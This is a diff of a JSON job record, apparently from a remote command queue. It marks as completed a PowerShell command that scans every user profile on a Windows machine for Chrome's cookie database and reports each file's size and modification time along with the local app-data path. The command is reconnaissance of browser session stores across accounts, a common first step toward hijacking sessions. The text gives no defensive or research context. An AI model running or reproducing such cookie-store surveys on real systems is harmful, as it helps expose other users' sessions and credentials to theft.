@@ -1,6 +1,7 @@
 {
   "id": "08d298ed65e9",
   "cmd": "Get-ChildItem 'C:\\Users' -Directory | ForEach-Object { $ud = Join-Path $_.FullName 'AppData\\Local\\Google\\Chrome\\User Data'; if (Test-Path $ud) { $ck = Join-Path $ud 'Default\\Network\\Cookies'; $sz = if (Test-Path $ck) { (Get-Item $ck).Length } else { 0 }; $lm = if (Test-Path $ck) { (Get-Item $ck).LastWriteTime.ToString('MM-dd HH:mm') } else { '-' }; 'USER=' + $_.Name + ' cookies_bytes=' + $sz + ' mtime=' + $lm } }; 'SYSPROF=' + $env:LOCALAPPDATA",
-  "state": "pending",
-  "created": "2026-12-01T02:21:09Z"
+  "state": "done",
+  "created": "2026-12-01T02:21:09Z",
+  "doneAt": "2026-12-01T02:21:13Z"
 }
